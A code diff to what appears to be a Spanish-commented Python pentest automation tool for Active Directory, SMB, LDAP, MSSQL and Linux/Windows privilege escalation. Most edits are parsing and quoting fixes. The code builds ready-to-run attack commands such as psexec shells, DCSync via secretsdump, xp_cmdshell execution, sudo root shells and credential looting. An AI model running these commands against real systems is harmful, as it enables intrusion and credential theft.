@@ -1097,7 +1097,10 @@ def _run_capture_progressive(cmd, timeout=1800, stall_timeout=300, poll_interval
         except subprocess.TimeoutExpired:
             proc.kill()
             proc.wait()
-        if not stalled:
+        if stalled:
+            warn(f"'{cmd[0]}' llevaba {stall_timeout}s sin escribir nada — lo corto y uso la salida "
+                 "PARCIAL; repite este comando a mano si falta algo.")
+        else:
             warn(f"'{cmd[0]}' superó el techo de seguridad de {timeout}s (seguía progresando) — "
                  "uso la salida parcial; si hace falta más margen, repite este comando a mano.")
     th.join(timeout=5)
@@ -1729,10 +1732,11 @@ def _cred_note(u, secret):
 def _url_sec(secret, is_hash=False):
     """Secreto para la forma URL de impacket 'DOMINIO/user:SEC@host' (GetUserSPNs/GetNPUsers/
     secretsdump/dacledit…): '' cuando es un hash (va aparte por -hashes) o no hay secreto, la
-    contraseña REAL por defecto, o '***' enmascarada con --hide-secrets. Puro → testeable."""
+    contraseña REAL (shlex-quote: '$', '&' o espacios rompían el comando pegado; NO la envuelvas en
+    más comillas) por defecto, o '***' enmascarada con --hide-secrets. Puro → testeable."""
     if is_hash or not secret:
         return ""
-    return secret if SHOW_SECRETS else "***"
+    return shlex.quote(secret) if SHOW_SECRETS else "***"
 
 
 def _env_pw_note(var, pw):
@@ -1791,7 +1795,7 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
             tgt_cmd = (f"impacket-getTGT {dom}/{uq} -hashes :{hv}" if is_hash
                        else f"impacket-getTGT {dom}/{uq}:{_url_sec(secret)}")
             return (f"{tgt_cmd}   # si falla con KRB_AP_ERR_SKEW (reloj desincronizado): sudo ntpdate {ip}\n"
-                    f"export KRB5CCNAME={u}.ccache\n"
+                    f"export KRB5CCNAME={shlex.quote(u + '.ccache')}\n"
                     f"evil-winrm -i {target}{_ew_extra} -r {dom.upper()}   # shell por WinRM vía Kerberos: evil-winrm "
                     "lee el ticket de KRB5CCNAME (ya exportado; vale en todas sus versiones) y el principal "
                     "sale del ticket (NTLM restringido en el DC y nxc winrm no habla Kerberos)")
@@ -1805,7 +1809,7 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
             return f"impacket-psexec -hashes :{hv} {uq}@{ip}   # shell SYSTEM si la cuenta es admin local (si no, wmiexec/smbexec o enum con nxc)"
         return f"impacket-psexec {uq}:{_url_sec(secret)}@{ip}   # shell SYSTEM si es admin local; si no, 'nxc smb {ip} -u {u} -p … --shares --users'"
     if np == "ssh":
-        return f"ssh {u}@{ip}" + (f" -p {port}" if port and port != 22 else "") + "   # sesión SSH con la credencial confirmada → enumera privesc (sudo -l/SUID)"
+        return f"ssh {shlex.quote(f'{u}@{ip}')}" + (f" -p {port}" if port and port != 22 else "") + "   # sesión SSH con la credencial confirmada → enumera privesc (sudo -l/SUID)"
     if np == "rdp":
         # pass-the-hash en xfreerdp es '/pth:<NT>' (no '/p::<hash>', que se manda como contraseña literal)
         _rdp_auth = f"/pth:{hv}" if is_hash else f"/p:{sec}"
@@ -5283,6 +5287,18 @@ def _ldapsearch_bind_error(out):
     return m.group(1).strip() if m else None
 
 
+def _ldapsearch_query_error(rc, out):
+    """Motivo por el que una consulta `ldapsearch` (ya con bind) NO se completó, o None. 'result: 32'
+    (noSuchObject) es el 'no existe' normal de un contenedor opcional; 4 (sizeLimit) es parcial. Puro."""
+    if rc is None:
+        return "timeout"
+    m = re.search(r"(?m)^result:[ \t]*(\d+)[ \t]*(.*)$", out or "")
+    if m and int(m.group(1)) not in (0, 32):
+        return f"result: {m.group(1)} {m.group(2).strip()}" + (" (resultado PARCIAL)" if m.group(1) == "4" else "")
+    m = re.search(r"(?m)^ldap_(?:result|search(?:_ext)?):[ \t]*(.+)$", out or "")
+    return m.group(1).strip() if m else None
+
+
 def _parse_ldap_pre2k(out):
     """Cuentas de equipo 'pre-creadas' (compatibles NT4/pre-Windows-2000) de la salida de
     `ldapsearch ... (&(objectClass=computer)(userAccountControl=4128))` (LDIF). 4128 =
@@ -5294,9 +5310,9 @@ def _parse_ldap_pre2k(out):
     ninguna. Puro → testeable sin red."""
     names = []
     for block in re.split(r"\n\s*\n", out or ""):
-        m = re.search(r"^sAMAccountName:\s*(\S+)", block, re.M)
-        if m:
-            names.append(m.group(1))
+        name = _ldif_sam(block)
+        if name:
+            names.append(name)
     return names
 
 
@@ -5311,9 +5327,9 @@ def _parse_unconstrained_delegation(out):
     como sugerencia manual. [] si no hay ninguno. Puro → testeable sin red."""
     names = []
     for block in re.split(r"\n\s*\n", out or ""):
-        m = re.search(r"^sAMAccountName:\s*(\S+)", block, re.M)
-        if m:
-            names.append(m.group(1))
+        name = _ldif_sam(block)
+        if name:
+            names.append(name)
     return names
 
 
@@ -5335,6 +5351,22 @@ def _ldif_first(block, attr):
     """Primer valor de un atributo LDIF en un bloque, o '' si no está. Puro."""
     vals = _ldif_all(block, attr)
     return vals[0] if vals else ""
+
+
+def _ldif_sam(block):
+    """sAMAccountName de un bloque LDIF, o ''. La línea ENTERA (puede llevar espacios) y, si viene
+    como 'sAMAccountName:: …' (ldapsearch codifica así todo valor no ASCII), decodificada. Antes
+    salía una cuenta llamada ':'. Base64 roto → ''. Puro."""
+    m = re.search(r"(?mi)^sAMAccountName:(:?)[ \t]*(.+)$", block)
+    if not m:
+        return ""
+    val = m.group(2).strip()
+    if m.group(1):
+        try:
+            val = base64.b64decode(val, validate=True).decode("utf-8", "replace")
+        except ValueError:
+            return ""
+    return re.sub(r"[\x00-\x1f\x7f-\x9f]", "", val).strip()
 
 
 def _rdn_cn(dn):
@@ -5359,11 +5391,11 @@ def _parse_rodc_ldap(out):
     denegada). Puro → testeable sin red."""
     rodcs = []
     for block in re.split(r"\n\s*\n", out or ""):
-        m = re.search(r"(?mi)^sAMAccountName:\s*(\S+)", block)
-        if not m:
+        name = _ldif_sam(block)
+        if not name:
             continue
         rodcs.append({
-            "name": m.group(1),
+            "name": name,
             "dns": _ldif_first(block, "dNSHostName"),
             "managedby": _ldif_first(block, "managedBy"),
             "reveal_on_demand": _ldif_all(block, "msDS-RevealOnDemandGroup"),
@@ -5381,9 +5413,9 @@ def _ldif_samaccountnames(out):
     si no hay ninguno. Puro → testeable sin red."""
     names = []
     for block in re.split(r"\n\s*\n", out or ""):
-        m = re.search(r"(?mi)^sAMAccountName:\s*(\S+)", block)
-        if m and m.group(1) not in names:
-            names.append(m.group(1))
+        name = _ldif_sam(block)
+        if name and name not in names:
+            names.append(name)
     return names
 
 
@@ -5402,13 +5434,13 @@ def _parse_constrained_deleg(out):
     si no hay ninguna. Puro → testeable sin red."""
     accts = []
     for block in re.split(r"\n\s*\n", out or ""):
-        m = re.search(r"(?mi)^sAMAccountName:\s*(\S+)", block)
-        if not m:
+        name = _ldif_sam(block)
+        if not name:
             continue
         targets = _ldif_all(block, "msDS-AllowedToDelegateTo")
         uac = re.search(r"(?mi)^userAccountControl:\s*(\d+)", block)
         pt = bool(int(uac.group(1)) & 0x1000000) if uac else False
-        accts.append({"name": m.group(1), "targets": targets, "protocol_transition": pt})
+        accts.append({"name": name, "targets": targets, "protocol_transition": pt})
     return accts
 
 
@@ -5633,9 +5665,13 @@ def _smb_ad_enum(res, nxc, ip, auth_user=None, anon_readable=False, base=None):
     # anónimo no lo hacía (#18).
     _all_sidusers = re.findall(r"\d+:\s+[^\s\\]+\\(.+?)\s+\(SidTypeUser\)", out)
     users = [u for u in _all_sidusers if not u.endswith("$")]
+    _rid_cut = rc is not None and rc < 0   # cortado por estancamiento/techo: lo visto no es todo
+    if _rid_cut:
+        res["findings"].append(("info", "AD: el RID cycling se cortó antes de terminar → usuarios, equipos y "
+                                        "grupos por RID son una lista PARCIAL (repite --rid-brute a mano)"))
     if users:
         uniq = sorted(set(users))
-        _rid_f = (f"AD: {len(uniq)} usuarios por RID cycling: "
+        _rid_f = (f"AD: {len(uniq)} usuarios por RID cycling{' (PARCIAL)' if _rid_cut else ''}: "
                                         f"{', '.join(uniq[:15])}" + (" …" if len(uniq) > 15 else ""))
         res["findings"].append(("alta", _rid_f))
         _attach_cmd(res, _rid_f, [
@@ -5710,7 +5746,7 @@ _SMB_LOOT_RE = re.compile(
 # nombre es TODO lo que hay entre el prefijo y la columna de permisos (READ/WRITE, unidos por
 # comas sin espacios). perms = ",".join(access) → "READ" | "WRITE" | "READ,WRITE".
 _NXC_SHARE_RE = re.compile(
-    r"^SMB\s+\S+\s+\d+\s+\S+\s+(?P<name>.+?)\s+(?P<perm>(?:READ|WRITE)(?:,(?:READ|WRITE))*)(?:\s|$)")
+    r"^SMB\s+\S+\s+\d+\s+\S+\s+(?P<name>\S+(?: \S+)*?)\s+(?P<perm>(?:READ|WRITE)(?:,(?:READ|WRITE))*)(?:\s|$)")
 
 
 def _smb_readable_shares(out):
@@ -5728,7 +5764,9 @@ def _smb_readable_shares(out):
     shares = []
     for line in out.splitlines():
         m = _NXC_SHARE_RE.match(line)
-        if not m:
+        # La columna de permisos empieza tras el nombre rellenado a 15 + un espacio: más allá es el
+        # comentario ('Solo READ para auditoria' creaba un share legible inexistente).
+        if not m or m.start("perm") - m.start("name") > max(15, len(m.group("name"))) + 1:
             continue
         name = m.group("name").strip()
         if "READ" in m.group("perm") and name not in skip and not name.startswith("-"):
@@ -5885,6 +5923,12 @@ def _loot_trivial_value(match_text):
     return (not val) or (val.isdigit() and len(val) <= 5) or val.lower() in _LOOT_TRIVIAL_VALUES
 
 
+# La etiqueta de sudoers 'NOPASSWD: /ruta' / 'PASSWD: ALL' casa como 'clave: valor' pero no es un
+# secreto (y ocho líneas así agotaban el cupo y tapaban la contraseña de verdad). Solo en
+# MAYÚSCULAS y seguida de lo que admite sudoers: 'PASSWD: hunter2' sí es un secreto.
+_SUDOERS_TAG_RE = re.compile(r"(?:NOPASSWD|PASSWD):\s*(?:[A-Z_]+:\s*)*(?:ALL\b|!?/|sudoedit\b)")
+
+
 def _loot_grep(text):
     """Coincidencias de _LOOT_PATTERNS en `text`, como lista de (etiqueta, línea_recortada),
     deduplicadas, hasta _LOOT_HITS_PER_FILE. Exige un VALOR (no la palabra suelta) → pocos FP.
@@ -5908,7 +5952,10 @@ def _loot_grep(text):
                 break
             continue
         for label, rx in _LOOT_PATTERNS:
-            _lm = rx.search(s)
+            if label in _LOOT_ASSIGN_LABELS:            # la 1ª coincidencia que no sea de sudoers
+                _lm = next((m for m in rx.finditer(s) if not _SUDOERS_TAG_RE.match(s, m.start())), None)
+            else:
+                _lm = rx.search(s)
             if _lm and label in _LOOT_ASSIGN_LABELS and _loot_trivial_value(_lm.group(0)):
                 continue                                # 'MinimumPasswordAge = 1', 'secret: true', 'api_key: null'
             if _lm:
@@ -7977,6 +8024,9 @@ def fp_ldap(ip, ports, services, host, deep, base=None):
                   note="vuelca los usuarios del dominio por LDAP (nombres, descripciones, último login)")
             if _nxc_has_data(users_out):
                 ldap_users = _parse_nxc_userlist(users_out)
+                if rc is not None and rc < 0:
+                    res["findings"].append(("info", "AD (anónimo): la enumeración LDAP --users se cortó antes de "
+                        f"terminar → {len(ldap_users)} usuario(s) es una lista PARCIAL (repite a mano)"))
                 if ldap_users and base:
                     try:
                         _merge_write_ad_users(base, ldap_users)
@@ -13033,7 +13083,8 @@ def _parse_kerbrute_spray(out):
     users = []
     for line in (out or "").splitlines():
         clean = _ANSI_RE.sub("", line)
-        m = re.search(r"VALID LOGIN(?: WITH ERROR)?:\s*([^\s@:]+)", clean)
+        # el usuario puede llevar espacios (sale de ad_users.txt): llega hasta la '@' o ':'
+        m = re.search(r"VALID LOGIN(?: WITH ERROR)?:\s*([^@:\s](?:[^@:]*[^@:\s])?)", clean)
         if m:
             users.append(m.group(1))
     return list(dict.fromkeys(users))
@@ -14257,6 +14308,10 @@ def _split_ssh_enum(out):
 _SUDO_LINE_RE = re.compile(r"^[ \t]*\(([^)]+)\)[ \t]*(NOPASSWD:\s*)?(.+?)[ \t]*$", re.M)
 
 
+# sudo aplica la ÚLTIMA regla que case: con '(ALL : ALL) ALL' además, la NOPASSWD puede no mandar.
+_SUDO_LAST_RULE = " (si «(ALL) ALL» va después en sudoers puede pedir contraseña igual: compruébalo con 'sudo -n <bin>')"
+
+
 def _parse_sudo_l(out):
     """De la salida de 'sudo -l' → (all_nopasswd, all_pw, [binarios NOPASSWD concretos]).
     Deliberadamente laxo (hay muchos formatos de sudoers): si no reconoce nada, devuelve
@@ -14495,16 +14550,10 @@ def _ssh_post_enum(res, ip, port, user, password):
         _na_cmd = f"ssh {user}@{ip} -p {port} 'sudo /bin/sh'   # NOPASSWD: ALL confirmado por sudo -l"
         res["next"].append(_na_cmd)
         _attach_cmd(res, _na_f, [_na_cmd])
-    elif all_pw:
-        _ap_f = (f"SSH ({user}): sudo para TODOS los comandos — probablemente la misma "
-            f"contraseña que «{user}» ya usa para SSH")
-        res["findings"].append(("critica", _ap_f))
-        _ap_cmd = f"ssh {user}@{ip} -p {port} -t 'sudo /bin/sh'   # pide contraseña, prueba la de SSH"
-        res["next"].append(_ap_cmd)
-        _attach_cmd(res, _ap_f, [_ap_cmd])
-    elif sudo_bins:
+    if sudo_bins and not all_nopasswd:
         shown_bins = ", ".join(sudo_bins[:8]) + (" …" if len(sudo_bins) > 8 else "")
-        _sb_f = f"SSH ({user}): sudo NOPASSWD en binario(s) concreto(s) — {shown_bins}"
+        _sb_f = (f"SSH ({user}): sudo NOPASSWD en binario(s) concreto(s) — {shown_bins}"
+                 + (_SUDO_LAST_RULE if all_pw else ""))
         res["findings"].append(("alta", _sb_f))
         _sb_cmds = []
         for b in sudo_bins[:8]:
@@ -14513,7 +14562,14 @@ def _ssh_post_enum(res, ip, port, user, password):
             res["next"].append(_c)
             _sb_cmds.append(_c)
         _attach_cmd(res, _sb_f, _sb_cmds[:3])
-    elif re.search(r"must have a tty|a password is required|no tty present", sudo_raw, re.I):
+    if all_pw and not all_nopasswd:
+        _ap_f = (f"SSH ({user}): sudo para TODOS los comandos — probablemente la misma "
+            f"contraseña que «{user}» ya usa para SSH")
+        res["findings"].append(("critica", _ap_f))
+        _ap_cmd = f"ssh {user}@{ip} -p {port} -t 'sudo /bin/sh'   # pide contraseña, prueba la de SSH"
+        res["next"].append(_ap_cmd)
+        _attach_cmd(res, _ap_f, [_ap_cmd])
+    if not (all_nopasswd or all_pw or sudo_bins) and re.search(r"must have a tty|a password is required|no tty present", sudo_raw, re.I):
         res["findings"].append(("info", f"SSH ({user}): «sudo -l» no se pudo listar sin tty (sudoers con "
             f"requiretty) — pruébalo a mano: ssh {user}@{ip} -p {port} -t 'sudo -l'"))
 
@@ -14930,7 +14986,7 @@ def _db_enum_mssql(res, ip, port, user, password, is_hash):
         if "login failed" not in out.lower() and "authentication" not in out.lower():
             break   # no fue fallo de auth (timeout/otro): no reintentes el otro modo
     dbs = _parse_mssqlclient_col(out)
-    _step(res, f"impacket-mssqlclient {user}:{password if SHOW_SECRETS else '***'}@{ip} -port {port}"
+    _step(res, f"impacket-mssqlclient {shlex.quote(user)}:{_url_sec(password)}@{ip} -port {port}"
                + (" -windows-auth" if wauth_used else "") + "  ->  SELECT name FROM sys.databases",
           bool(dbs), out, note="listar las bases de datos con la credencial")
     if not dbs:
@@ -15002,7 +15058,7 @@ def _db_enum_mssql(res, ip, port, user, password, is_hash):
                 "(ninguno resultó sysadmin en la prueba) — revisa con cada uno accesos a BBDD y linked servers")
             res["findings"].append(("alta", _imp_f))
             _attach_cmd(res, _imp_f, [
-                f"impacket-mssqlclient {user}:{password if SHOW_SECRETS else '***'}@{ip} -port {port}"
+                f"impacket-mssqlclient {shlex.quote(user)}:{_url_sec(password)}@{ip} -port {port}"
                 + (" -windows-auth" if wauth_used else "")
                 + f"   # -> EXECUTE AS LOGIN='{imp[0]}'; SELECT SYSTEM_USER; revisa accesos/BBDD/linked con cada login impersonable"])
         if linked:
@@ -15010,7 +15066,7 @@ def _db_enum_mssql(res, ip, port, user, password, is_hash):
                 "(no dieron sysadmin en la prueba, ni directo ni impersonando) — revísalos a mano")
             res["findings"].append(("alta", _lnk_f))
             _attach_cmd(res, _lnk_f, [
-                f"impacket-mssqlclient {user}:{password if SHOW_SECRETS else '***'}@{ip} -port {port}"
+                f"impacket-mssqlclient {shlex.quote(user)}:{_url_sec(password)}@{ip} -port {port}"
                 + (" -windows-auth" if wauth_used else "")
                 + f"   # -> EXEC('SELECT SYSTEM_USER, IS_SRVROLEMEMBER(''sysadmin'')') AT [{linked[0]}]; encadena linked servers si uno corre con más privilegios"])
     res["findings"].append(("info", f"MSSQL (cred {user}): xp_cmdshell {'ACTIVADO' if xp_on else 'desactivado'}; "
@@ -15077,7 +15133,7 @@ def _db_enum(res, proto, ip, port, user, password, base, is_hash=False):
             return f"mysql -h {ip} -u {user} -p -e 'SELECT * FROM {target} LIMIT 50'   # {note}"
         if proto == "postgres":
             return f"psql -h {ip} -U {user} -c 'SELECT * FROM {target} LIMIT 50'   # {note}"
-        return (f"impacket-mssqlclient {user}:{password if SHOW_SECRETS else '***'}@{ip} -port {port}"
+        return (f"impacket-mssqlclient {shlex.quote(user)}:{_url_sec(password)}@{ip} -port {port}"
                 f"  ->  SELECT TOP 50 * FROM {target}   # {note}")
     _dbs_f = (f"{proto.upper()} (cred {user}): {len(dbs)} base(s) de datos; de "
         f"usuario: {', '.join(user_dbs) if user_dbs else 'ninguna (solo de sistema)'}")
@@ -15114,7 +15170,7 @@ def _db_enum(res, proto, ip, port, user, password, base, is_hash=False):
         except OSError as _swallowed:
             warn(f"no pude guardar la salida de la enumeración de BD: {_swallowed}")
     if proto == "mssql":
-        res["next"].append(f"impacket-mssqlclient {user}:{password if SHOW_SECRETS else '***'}@{ip}"
+        res["next"].append(f"impacket-mssqlclient {shlex.quote(user)}:{_url_sec(password)}@{ip}"
                            + ("" if user.lower() == "sa" else " -windows-auth")
                            + "   ->  enable_xp_cmdshell; xp_cmdshell 'whoami'   # RCE si eres sysadmin / EXECUTE AS para impersonar a sa")
     elif proto == "mysql":
@@ -16417,7 +16473,8 @@ _WINPEAS_PRIV_EXPLOIT = {
 
 # Línea de la tabla de 'whoami /priv' (formato Windows FIJO, lo incluye winPEAS verbatim): el
 # nombre del privilegio y su estado (Enabled/Disabled) van SIEMPRE en la misma línea.
-_WIN_PRIV_STATE_RE = re.compile(r"(Se[A-Za-z]+Privilege)\b.*?\b(Enabled|Disabled)\b")
+# el estado también en español ('Habilitada', 'Deshabilitado')
+_WIN_PRIV_STATE_RE = re.compile(r"(Se[A-Za-z]+Privilege)\b.*?\b(Enabled|Disabled|Habilitad[oa]|Deshabilitad[oa])\b")
 
 
 _WINPEAS_PRIV_KV_RE = re.compile(r"(Se[A-Za-z]+Privilege)\s*:\s*((?:SE_PRIVILEGE_[A-Z_]+|DISABLED)(?:\s*,\s*SE_PRIVILEGE_[A-Z_]+)*)")
@@ -16435,11 +16492,11 @@ def _parse_win_privs(out):
     for line in lines:                                   # (1) tabla con estado explícito
         m = _WIN_PRIV_STATE_RE.search(line)
         if m:
-            en = m.group(2).lower() == "enabled"
+            en = m.group(2).lower().startswith(("enabled", "habilitad"))
             state[m.group(1)] = state.get(m.group(1), False) or en
     for line in lines:                                   # (2) nombre suelto (token-held)
         s = line.strip().lstrip("*-•·>+\t ").strip()
-        if re.fullmatch(r"Se[A-Za-z]+Privilege", s) and s not in state and "disabled" not in line.lower():
+        if re.fullmatch(r"Se[A-Za-z]+Privilege", s) and s not in state and not re.search(r"disabled|deshabilitad", line, re.I):
             state[s] = True
     # (3) winPEASexe ('Current [process] token privileges', igual en las versiones de 2021 y en
     # las actuales): Beaprint.DictPrint → '    SePriv: <LuidAttributes>', donde el valor es el enum
@@ -16677,8 +16734,10 @@ _WIN_GROUP_SID_PRIV = {
     "S-1-5-32-550": ("Print Operators", "cargar drivers en el DC (SeLoadDriver)"),
     "S-1-5-32-578": ("Hyper-V Administrators", "control total de las máquinas virtuales (incluido un DC virtual)"),
 }
+# Se ancla en la columna Tipo + SID (un SID suelto de una ACL no es pertenencia); los atributos, en
+# cualquier idioma.
 _WIN_GROUPS_ROW_RE = re.compile(
-    r"\b(?:Alias|Group|Well-known group)\s+(S-1-5-32-\d+)\s+(.*(?:Mandatory group|deny only|Enabled).*)$")
+    r"\b(?:Alias|Group|Grupo|Well-known group|Grupo conocido)\s+(S-1-5-32-\d+)\s+(\S.*)$")
 
 
 def _win_group_findings(out):
@@ -16693,7 +16752,7 @@ def _win_group_findings(out):
         sid, attrs = m.group(1), m.group(2)
         if sid == "S-1-5-32-544":
             seen.add(sid)
-            if "deny only" in attrs:
+            if "deny only" in attrs or "denegar" in attrs.lower():
                 found.append(("media", "privesc Windows: eres administrador local pero con el token FILTRADO por UAC "
                               "(Administrators como 'deny only') → hace falta una sesión elevada o saltarse UAC"))
             else:
@@ -16711,6 +16770,9 @@ def _winpeas_findings(out):
     'sc qc') en un resultado _fp con hallazgos + comandos de explotación concretos. Solo señales
     de formato ESTABLE (ver el comentario de _WINPEAS_PRIV_EXPLOIT). Puro → testeable sin red."""
     res = _fp("winpeas", "Privesc Windows (winPEAS / enum offline)", [])
+    if not (out or "").strip():
+        res["findings"].append(("info", "volcado vacío: NO se analizó nada (revisa cómo lo guardaste)"))
+        return res
     for priv, enabled in sorted(_parse_win_privs(out).items()):
         if priv not in _WINPEAS_PRIV_EXPLOIT:
             continue
@@ -16951,14 +17013,11 @@ def _linpeas_findings(out):
         res["findings"].append(("critica", txt))
         _c = "sudo /bin/sh   # NOPASSWD: ALL confirmado por 'sudo -l'"
         res["next"].append(_c); _attach_cmd(res, txt, [_c])
-    elif all_pw:
-        txt = "privesc Linux: sudo para TODO (pide contraseña) → prueba la contraseña del propio usuario"
-        res["findings"].append(("alta", txt))
-        _c = "sudo -i   # pide contraseña; prueba la del usuario actual"
-        res["next"].append(_c); _attach_cmd(res, txt, [_c])
-    elif sudo_bins:
+    # 'elif' no: '(ALL : ALL) ALL' + una regla NOPASSWD es lo típico del grupo sudo, y sin la
+    # contraseña del usuario el binario NOPASSWD es el único vector usable (va primero).
+    if sudo_bins and not all_nopasswd:
         shown = ", ".join(sudo_bins[:8]) + (" …" if len(sudo_bins) > 8 else "")
-        txt = f"privesc Linux: sudo NOPASSWD en binario(s) concreto(s) — {shown}"
+        txt = f"privesc Linux: sudo NOPASSWD en binario(s) concreto(s) — {shown}" + (_SUDO_LAST_RULE if all_pw else "")
         res["findings"].append(("alta", txt))
         _cmds = []
         for b in sudo_bins[:8]:
@@ -16966,6 +17025,11 @@ def _linpeas_findings(out):
                   else f"https://gtfobins.github.io/gtfobins/{b}/#sudo   # NOPASSWD confirmado por 'sudo -l'")
             res["next"].append(_c); _cmds.append(_c)
         _attach_cmd(res, txt, _cmds[:3])
+    if all_pw and not all_nopasswd:
+        txt = "privesc Linux: sudo para TODO (pide contraseña) → prueba la contraseña del propio usuario"
+        res["findings"].append(("alta", txt))
+        _c = "sudo -i   # pide contraseña; prueba la del usuario actual"
+        res["next"].append(_c); _attach_cmd(res, txt, [_c])
     # 2) grupos peligrosos (línea de 'id'/'groups')
     gline = " ".join(l for l in text.splitlines()
                      if re.search(r"\b(uid|gid|groups)=", l) or l.strip().lower().startswith(("groups", "grupos")))
@@ -17747,7 +17811,7 @@ def _dump_posture_batch2(res, base_cmd, shown_base, ip, u, p, is_hash):
                     "limpio (Credential Guard-like). Alternativas conocidas (sueltan binario, más ruidosas que lsassy): "
                     "nanodump/handlekatz/procdump — palantir no las encadena (dejan artefactos)")
         res["findings"].append(("media", _ppl_txt))
-        _ppl_sec_url = p if SHOW_SECRETS else "***"
+        _ppl_sec_url = shlex.quote(p) if SHOW_SECRETS else "***"
         _ppl_auth = (f"-u {shlex.quote(u)} -H {_ppl_sec_url}" if is_hash
                      else f"-u {shlex.quote(u)} -p {_ppl_sec_url}")
         _attach_cmd(res, _ppl_txt, [
@@ -18242,7 +18306,7 @@ def _acl_chain_cmds(grp, u, secret, is_hash, domain, ip, base_dn):
     gq = shlex.quote(grp)
     cred_bloody = f"-u {uq} -p " + _sec_disp(secret, is_hash)
     bloody_base = f"bloodyAD --host {ip} -d {domain} {cred_bloody}"
-    sd_sec = secret if SHOW_SECRETS else "***"
+    sd_sec = shlex.quote(secret) if SHOW_SECRETS else "***"
     nxc_auth = f"-H {sd_sec}" if is_hash else f"-p {sd_sec}"
     if is_hash:
         dacledit_auth = f"-hashes :{sd_sec} {domain}/{uq}"
@@ -18269,6 +18333,16 @@ def _acl_chain_cmds(grp, u, secret, is_hash, domain, ip, base_dn):
     return cmds
 
 
+def _tool_error_line(out):
+    """Último error de impacket/nxc en `out` (línea '[-] …' o excepción de Python), o ''. Ambos
+    suelen salir con exit 0, así que el rc no sirve. El aviso de ccache de Kerberos es rutina. Puro."""
+    errs = [ln[ln.find("[-]"):] if "[-]" in ln else ln
+            for ln in _ANSI_RE.sub("", out or "").splitlines()
+            if ("[-]" in ln and "CCache file is not found" not in ln)
+            or re.match(r"[\w.]*(?:Error|Exception)\b", ln)]
+    return errs[-1].strip()[:200] if errs else ""
+
+
 def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_args, shown_auth, seen):
     """Mini-BloodHound de UNA pregunta: ¿esta credencial tiene una ruta DIRECTA a Domain Admin
     por una ACL mal puesta, sin necesidad de BloodHound/Neo4j? Con 'nxc -M daclread' (filtrando
@@ -18286,9 +18360,18 @@ def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_a
     Zerologon/noPac. Caso real que lo motivó: CT059 tenía GenericAll sobre Domain Admins (era la
     ruta del assessment) y palantir no tenía forma de verlo solo — había que tirar de BloodHound
     a mano."""
+    dacl_calls, dacl_fail = [], []
+
     def _dacl(opts):
         rc_, out_ = _run_capture_retry([nxc, "ldap", ip] + auth_args + ["-M", "daclread", "-o"] + opts,
                                        timeout=90, quiet=True)
+        dacl_calls.append(opts)
+        if not _daclread_has_ace(out_) and not _daclread_unresolved(out_):
+            _why = "timeout" if rc_ is None else _tool_error_line(out_)
+            if not _why and (out_ or "(sin salida").startswith("(sin salida"):
+                _why = "sin salida"
+            if _why:
+                dacl_fail.append(_why)
         for _msg in _daclread_unresolved(out_):
             _add_once(res, "info",
                       f"AD (cred {u}): daclread NO se pudo comprobar — «{_msg}»: no leyó la DACL, así que "
@@ -18330,7 +18413,7 @@ def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_a
     if dcsync_viable and _add_once(res, "critica", _dcsync_txt, "DCSync viable", seen):
         # impacket-secretsdump: formato de auth DISTINTO según sea pass-the-hash o contraseña (antes
         # siempre salía 'user:***@ip', inválido con -H). Hash → '-hashes :<nt>' + 'user@ip'; contraseña → 'user:***@ip'.
-        _sd_sec = secret if SHOW_SECRETS else "***"
+        _sd_sec = shlex.quote(secret) if SHOW_SECRETS else "***"
         if is_hash:
             auth_sd = f"-hashes :{_sd_sec} {domain}/{shlex.quote(u)}@{ip}"
         else:
@@ -18446,12 +18529,22 @@ def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_a
                 res["next"].append(
                     f"{_tk_base} set object {shlex.quote(acc)} servicePrincipalName   "
                     f"# 4) LIMPIEZA: borra el SPN que plantaste (sin -v lo quita) — deja la cuenta como estaba")
+    # Sin esto, 11 consultas fallidas se leían como 'no hay ACLs abusables'.
+    if dacl_fail:
+        _add_once(res, "info",
+                  f"AD (cred {u}): daclread NO concluyente en {len(dacl_fail)} de {len(dacl_calls)} consultas — "
+                  f"«{_m(dacl_fail[-1])}»: esas DACL NO se comprobaron; que no salga ninguna ACL abusable no "
+                  "significa que no la haya (revisa con BloodHound/bloodyAD)",
+                  f"AD (cred {u}): daclread NO concluyente", seen)
+
 
 
 def _parse_nxc_userlist(out):
-    """Nombres de usuario de una salida de `nxc --users` (SMB o LDAP): el 1er token de cada
-    fila de la tabla (tras el prefijo 'PROTO ip puerto host'), saltando banner/estado/
-    cabecera. Fuera cuentas de equipo ($). Puro → testeable en --selftest."""
+    """Nombres de usuario de una salida de `nxc --users`/`--admin-count` (SMB o LDAP): tras el
+    prefijo 'PROTO ip puerto host', todo lo que precede a la columna de fecha o '<never>' (o a 2+
+    espacios si no hay fecha). El nombre ENTERO: AD admite espacios, apóstrofos y acentos, y
+    quedarse con el 1er token inventaba 'John' de 'John Smith'. Salta banner/estado/cabecera y
+    cuentas de equipo ($). Puro → testeable en --selftest."""
     users, pre = [], re.compile(r"^\s*\S+\s+\S+\s+\d+\s+\S+\s+(.*)$")
     for line in out.splitlines():
         m = pre.match(line)
@@ -18460,9 +18553,11 @@ def _parse_nxc_userlist(out):
         payload = m.group(1).strip()
         if not payload or payload[0] in "[-" or payload.startswith("Enumerated"):
             continue
-        tok = payload.split()[0]
-        if re.fullmatch(r"[A-Za-z0-9._-]+", tok):   # sAMAccountName normal, sin '$' (equipos)
-            users.append(tok)
+        cols = re.match(r"^(.*?)\s+(?:\d{4}-\d\d-\d\d\b|<never>)", payload)
+        name = (cols.group(1) if cols else re.split(r"\s{2,}", payload)[0]).strip()
+        # fuera equipos ($), caracteres de control y los que un sAMAccountName no admite
+        if name and not name.endswith("$") and name.isprintable() and not re.search(r'["/\\\[\]:;|=,+*?<>]', name):
+            users.append(name)
     return list(dict.fromkeys(users))
 
 
@@ -18520,7 +18615,7 @@ def _parse_loggedon_users(out):
     return seen
 
 
-def _surface_ad_enum(res, u, mod, out, base=None, seen=None, is_dc=True, ip=None):
+def _surface_ad_enum(res, u, mod, out, base=None, seen=None, is_dc=True, ip=None, rc=0):
     """Saca como HALLAZGO lo accionable de la enum con credencial (lista de cuentas, ausencia
     de bloqueo) — no solo enterrado en el output crudo, igual que ya hace el enum anónimo.
